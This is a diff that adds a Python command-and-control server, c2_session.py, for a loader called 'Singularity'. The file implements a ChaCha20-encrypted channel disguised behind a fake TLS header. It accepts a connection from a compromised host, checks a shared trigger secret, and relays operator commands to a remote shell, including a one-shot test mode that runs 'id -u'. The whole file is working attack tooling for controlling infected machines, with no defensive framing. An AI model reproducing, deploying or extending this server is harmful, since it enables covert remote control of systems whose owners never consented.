@@ -1,0 +1,172 @@
+#!/usr/bin/env python3
+"""c2_session.py — terminal C2 for the Singularity loader (stdlib only).
+
+The loader sends a fake TLS record header, then a 16-byte client nonce.
+This server replies with a 16-byte server nonce; both derive a 32-byte
+session key with ChaCha20(secret, nonce=client_nonce[:12], ctr=1) over
+(client_nonce||server_nonce). Everything after that is framed:
+
+    u32be length | u32be counter | ChaCha20(payload)
+
+Nonce per frame is [dir, ctr:4 big-endian, 0…]. From the loader's side
+tx frames use dir 0 and rx frames dir 1, so the server mirrors that:
+send=1, recv=0.
+
+Usage:
+  c2_session.py --listen 8443 --secret 'TRIGGER_SECRET'
+  c2_session.py --listen 8443 --secret S --auto-cmd 'id -u'   # smoke test
+"""
+import argparse
+import os
+import select
+import socket
+import struct
+import sys
+import time
+
+MASK = 0xFFFFFFFF
+
+
+def rotl(v, n):
+    return ((v << n) & MASK) | (v >> (32 - n))
+
+
+def chacha_block(state):
+    x = list(state)
+    def qr(a, b, c, d):
+        x[a] = (x[a] + x[b]) & MASK; x[d] = rotl(x[d] ^ x[a], 16)
+        x[c] = (x[c] + x[d]) & MASK; x[b] = rotl(x[b] ^ x[c], 12)
+        x[a] = (x[a] + x[b]) & MASK; x[d] = rotl(x[d] ^ x[a], 8)
+        x[c] = (x[c] + x[d]) & MASK; x[b] = rotl(x[b] ^ x[c], 7)
+    for _ in range(10):
+        qr(0, 4, 8, 12); qr(1, 5, 9, 13); qr(2, 6, 10, 14); qr(3, 7, 11, 15)
+        qr(0, 5, 10, 15); qr(1, 6, 11, 12); qr(2, 7, 8, 13); qr(3, 4, 9, 14)
+    out = [(x[i] + state[i]) & MASK for i in range(16)]
+    return struct.pack("<16I", *out)
+
+
+def chacha20_xor(buf, key, nonce, counter):
+    state = list(struct.unpack("<4I", b"expand 32-byte k")) + \
+            list(struct.unpack("<8I", key)) + [counter] + \
+            list(struct.unpack("<3I", nonce))
+    out = bytearray()
+    for off in range(0, len(buf), 64):
+        ks = chacha_block(state)
+        state[12] = (state[12] + 1) & MASK
+        chunk = buf[off:off + 64]
+        out += bytes(a ^ b for a, b in zip(chunk, ks[:len(chunk)]))
+    return bytes(out)
+
+
+def recv_exact(sock, n):
+    buf = b""
+    while len(buf) < n:
+        c = sock.recv(n - len(buf))
+        if not c:
+            raise EOFError
+        buf += c
+    return buf
+
+
+def frame_nonce(direction, ctr):
+    return bytes([direction]) + struct.pack(">I", ctr) + b"\x00" * 7
+
+
+class Session:
+    def __init__(self, sock, key):
+        self.sock = sock
+        self.key = key
+        self.tx = 0
+        self.rx = 0
+
+    def send(self, data):
+        nonce = frame_nonce(1, self.tx)
+        ct = chacha20_xor(data, self.key, nonce, 0)
+        self.sock.sendall(struct.pack(">II", len(ct), self.tx) + ct)
+        self.tx += 1
+
+    def recv(self):
+        ln, ctr = struct.unpack(">II", recv_exact(self.sock, 8))
+        if ln > 65536 or ctr != self.rx:
+            raise EOFError
+        ct = recv_exact(self.sock, ln)
+        self.rx += 1
+        return chacha20_xor(ct, self.key, frame_nonce(0, ctr), 0)
+
+
+def handshake(sock, secret):
+    cn = recv_exact(sock, 16)
+    sn = os.urandom(16)
+    sock.sendall(sn)
+    buf = cn + sn
+    key = chacha20_xor(buf, secret, cn[:12], 1)
+    return key[:32]
+
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--listen", type=int, default=8443)
+    ap.add_argument("--bind", default="0.0.0.0")
+    ap.add_argument("--secret", default=os.environ.get("TRIGGER_SECRET", ""))
+    ap.add_argument("--auto-cmd", default=None,
+                    help="send this once, print output, exit (test mode)")
+    ap.add_argument("--timeout", type=float, default=15.0)
+    a = ap.parse_args()
+
+    if not a.secret:
+        sys.exit("--secret or TRIGGER_SECRET required")
+    secret = (a.secret + "0" * 32).encode()[:32]
+
+    srv = socket.socket()
+    srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    srv.bind((a.bind, a.listen))
+    srv.listen(1)
+    srv.settimeout(a.timeout)
+    conn, addr = srv.accept()
+    conn.settimeout(a.timeout)
+    print("[+] connection from %s:%d" % addr, file=sys.stderr)
+
+    recv_exact(conn, 29)              # fake TLS record header
+    sess = Session(conn, handshake(conn, secret))
+    print("[+] session established", file=sys.stderr)
+
+    if a.auto_cmd:
+        sess.send(a.auto_cmd.encode() + b"\n")
+        data = b""
+        end = time.time() + a.timeout
+        conn.settimeout(1.0)
+        while time.time() < end:
+            try:
+                data += sess.recv()
+            except socket.timeout:
+                if data:
+                    break
+            except EOFError:
+                break
+        sys.stdout.write(data.decode("utf-8", "replace"))
+        conn.close()
+        srv.close()
+        return 0
+
+    # interactive relay: stdin -> target, target -> stdout
+    conn.settimeout(None)
+    try:
+        while True:
+            r, _, _ = select.select([conn, sys.stdin.fileno()], [], [])
+            if conn in r:
+                data = sess.recv()
+                os.write(1, data)
+            if sys.stdin.fileno() in r:
+                data = os.read(0, 4096)
+                if not data:
+                    break
+                sess.send(data)
+    except (EOFError, KeyboardInterrupt, OSError):
+        pass
+    conn.close()
+    srv.close()
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
